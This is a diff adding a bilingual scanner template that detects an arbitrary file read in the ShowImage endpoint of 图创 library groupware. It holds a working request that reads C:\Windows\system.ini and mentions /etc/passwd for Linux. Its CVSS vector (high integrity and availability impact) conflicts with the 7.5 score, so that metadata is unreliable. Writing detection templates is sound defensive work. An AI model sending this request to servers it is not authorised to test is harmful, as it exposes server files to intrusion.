@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-tcltugroup-showimage-fileread
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/interlib/report/ShowImage?localPath=C:\Windows\system.ini'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "localPath 参数未过滤，读取 Windows system.ini 验证"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      for 16-bit app support
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 图创图书馆站群
+Lang:
+  - java
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 图创图书馆站群管理系统 ShowImage 任意文件读取漏洞
+    Description: |
+      图创软件图书馆站群管理系统 /interlib/report/ShowImage 的 localPath 参数未做路径校验，可读取服务器任意文件。
+      判定依据：读取 Windows system.ini 时响应包含固定注释 for 16-bit app support（所有 Windows 版本均有），命中即证明任意读取。
+      已知边界：仅适用于 Windows 部署，Linux 可改用 /etc/passwd 路径人工验证。
+    Solution: |
+      对 localPath 参数做白名单校验；升级官方补丁。
+  en:
+    Name: TuCang Library Groupware ShowImage Arbitrary File Read
+    Description: |
+      The localPath parameter of ShowImage lacks validation, allowing arbitrary file reads. Detection: Windows system.ini always contains the fixed comment 'for 16-bit app support'.
+      Known limits: Windows deployments only.
+    Solution: |
+      Whitelist the localPath parameter; apply vendor patches.
